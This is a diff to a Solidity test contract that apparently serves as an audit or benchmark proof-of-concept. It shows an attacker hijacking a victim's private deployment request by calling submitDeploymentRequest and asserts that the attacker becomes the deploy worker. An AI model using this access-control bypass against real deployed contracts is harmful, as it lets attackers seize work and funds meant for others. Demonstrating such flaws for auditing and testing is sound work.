@@ -6,32 +6,31 @@ contract Exploit_446_L02_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
 
-        address victim = address(0xBEEF);
-        address privateWorker = address(0xCAFE);
-        address attacker = address(0xA11CE);
+        address victim = address(0x1234);
+        address attacker = address(0xBAD);
+        address privateWorker = address(0xBEEF);
 
         _victim(victim);
         _attacker(attacker);
         _protocol(address(blueprint));
-        _measureToken(address(mockToken));
 
-        bytes32 pid = keccak256("private-deployment-project");
-        string memory proposal = "base64Proposal";
-        string memory url = "https://example.com";
-
+        // Victim creates a private deployment request specifying a private worker.
         vm.prank(victim);
-        bytes32 reqID = blueprint.createProjectIDAndPrivateDeploymentRequest(
-            pid, proposal, privateWorker, url
+        bytes32 requestID = blueprint.createProjectIDAndPrivateDeploymentRequest(
+            projectId, "proposal", privateWorker, "server"
         );
 
+        // Attacker, who is not the private worker, attempts to pick up the request.
         bytes memory data = abi.encodeWithSelector(
             bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)")),
-            pid,
-            reqID
+            projectId,
+            requestID
         );
+        bool ok = _bypass("attackerPicksPrivateRequest", address(blueprint), data);
+        assertTrue(ok, "bypass failed");
 
-        vm.prank(attacker);
-        bool ok = _bypass("privateWorkerRequestHijack", address(blueprint), data);
-        assertTrue(ok, "attacker could not hijack private-worker deployment request");
+        // Harmful outcome: attacker becomes the deploy worker.
+        (, address deployWorker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(deployWorker, attacker, "attacker not set as worker");
     }
 }
